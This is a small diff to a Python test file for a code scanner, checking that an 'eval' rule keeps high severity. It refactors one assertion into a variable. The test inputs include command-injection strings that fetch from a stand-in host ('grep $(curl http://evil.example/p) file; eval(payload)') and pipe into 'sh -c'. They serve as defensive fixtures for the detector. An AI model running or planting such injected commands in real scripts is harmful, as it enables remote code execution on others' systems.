@@ -192,7 +192,8 @@ def test_locked_eval_rule_stays_high_outside_a_real_search() -> None:
     assert resolve_rule_severity(rule, "README.md", ["# example eval(user_input)"], 0) == "high"
     assert resolve_rule_severity(rule, "scripts/run.sh", ["grep x y && eval(...)"], 0) == "high"
     assert resolve_rule_severity(rule, "README.md", ["grep x y | sh -c 'eval(1)'"], 0) == "high"
-    assert resolve_rule_severity(rule, "scripts/run.sh", ["grep $(curl http://evil.example/p) file; eval(payload)"], 0) == "high"
+    chained = "grep $(curl http://evil.example/p) file; eval(payload)"
+    assert resolve_rule_severity(rule, "scripts/run.sh", [chained], 0) == "high"
     assert resolve_rule_severity(rule, "scripts/run.sh", ['grep "$(curl http://evil.example)" "eval("'], 0) == "high"
     assert resolve_rule_severity(rule, "scripts/run.sh", ['grep "eval('], 0) == "high"
 
